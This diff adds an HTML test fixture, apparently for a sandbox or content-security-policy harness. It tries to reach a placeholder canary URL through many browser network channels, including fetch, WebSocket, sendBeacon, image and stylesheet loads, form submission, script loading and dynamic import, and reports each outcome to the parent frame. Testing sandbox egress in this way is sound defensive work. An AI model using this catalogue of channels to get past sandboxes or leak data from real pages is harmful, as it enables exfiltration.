@@ -1,0 +1,142 @@
+<p>Hostile network runtime attempts</p>
+<form id="net-form" action="__TESSIK_CANARY_URL__/form" method="get"></form>
+<script>
+(function () {
+  var CANARY = "__TESSIK_CANARY_URL__";
+  var reported = 0;
+  function post(probe, fields) {
+    var message = { tessikProbe: probe };
+    if (fields) {
+      for (var key in fields) {
+        if (Object.prototype.hasOwnProperty.call(fields, key)) {
+          message[key] = fields[key];
+        }
+      }
+    }
+    parent.postMessage(message, "*");
+  }
+  function attempt(vector, url, fn) {
+    reported += 1;
+    post("network-attempt", { vector: vector, url: url });
+    try {
+      var result = fn();
+      if (result && typeof result.then === "function") {
+        result.then(
+          function () { post("network-opened", { vector: vector }); },
+          function () {}
+        );
+      }
+    } catch (error) {
+      // Synchronous CSP refusals are expected for some vectors.
+    }
+  }
+  var wsUrl = CANARY.indexOf("https://") === 0
+    ? CANARY.replace(/^https:/, "wss:")
+    : CANARY.replace(/^http:/, "ws:");
+  attempt("fetch", CANARY + "/fetch", function () {
+    return fetch(CANARY + "/fetch");
+  });
+  attempt("xhr", CANARY + "/xhr", function () {
+    var request = new XMLHttpRequest();
+    request.open("GET", CANARY + "/xhr", true);
+    request.onload = function () { post("network-opened", { vector: "xhr" }); };
+    request.onerror = function () {};
+    request.send();
+    return null;
+  });
+  attempt("websocket", wsUrl + "/ws", function () {
+    var socket = new WebSocket(wsUrl + "/ws");
+    socket.onopen = function () { post("network-opened", { vector: "websocket" }); };
+    socket.onerror = function () {};
+    return null;
+  });
+  attempt("sendBeacon", CANARY + "/beacon", function () {
+    if (navigator && typeof navigator.sendBeacon === "function") {
+      navigator.sendBeacon(CANARY + "/beacon", "canary");
+    }
+    return null;
+  });
+  attempt("img", CANARY + "/img.png", function () {
+    var image = document.createElement("img");
+    image.src = CANARY + "/img.png";
+    image.onload = function () { post("network-opened", { vector: "img" }); };
+    document.body.appendChild(image);
+    return null;
+  });
+  attempt("link", CANARY + "/style.css", function () {
+    var link = document.createElement("link");
+    link.rel = "stylesheet";
+    link.href = CANARY + "/style.css";
+    document.head.appendChild(link);
+    return null;
+  });
+  attempt("import", CANARY + "/import.css", function () {
+    var style = document.createElement("style");
+    style.textContent = "@import url('" + CANARY + "/import.css');";
+    document.head.appendChild(style);
+    return null;
+  });
+  attempt("form", CANARY + "/form", function () {
+    var form = document.getElementById("net-form");
+    if (form && typeof form.submit === "function") {
+      form.submit();
+    }
+    return null;
+  });
+  attempt("base", CANARY + "/", function () {
+    var base = document.createElement("base");
+    base.href = CANARY + "/";
+    document.head.appendChild(base);
+    return null;
+  });
+  attempt("object", CANARY + "/object", function () {
+    var object = document.createElement("object");
+    object.data = CANARY + "/object";
+    document.body.appendChild(object);
+    return null;
+  });
+  attempt("embed", CANARY + "/embed", function () {
+    var embed = document.createElement("embed");
+    embed.src = CANARY + "/embed";
+    document.body.appendChild(embed);
+    return null;
+  });
+  attempt("video", CANARY + "/video.mp4", function () {
+    var video = document.createElement("video");
+    video.src = CANARY + "/video.mp4";
+    document.body.appendChild(video);
+    return null;
+  });
+  attempt("audio", CANARY + "/audio.mp3", function () {
+    var audio = document.createElement("audio");
+    audio.src = CANARY + "/audio.mp3";
+    document.body.appendChild(audio);
+    return null;
+  });
+  attempt("svgUse", CANARY + "/sprite.svg#icon", function () {
+    var namespace = "http://www.w3.org/2000/svg";
+    var svg = document.createElementNS(namespace, "svg");
+    var use = document.createElementNS(namespace, "use");
+    use.setAttribute("href", CANARY + "/sprite.svg#icon");
+    svg.appendChild(use);
+    document.body.appendChild(svg);
+    return null;
+  });
+  attempt("script", CANARY + "/script.js", function () {
+    var script = document.createElement("script");
+    script.src = CANARY + "/script.js";
+    script.onload = function () { post("network-opened", { vector: "script" }); };
+    document.body.appendChild(script);
+    return null;
+  });
+  attempt("dynamicImport", CANARY + "/dynamic.js", function () {
+    return import(CANARY + "/dynamic.js");
+  });
+  setTimeout(function () {
+    attempt("navigation", CANARY + "/nav", function () {
+      window.location.href = CANARY + "/nav";
+    });
+    post("network-summary", { attempted: reported });
+  }, 60);
+})();
+</script>
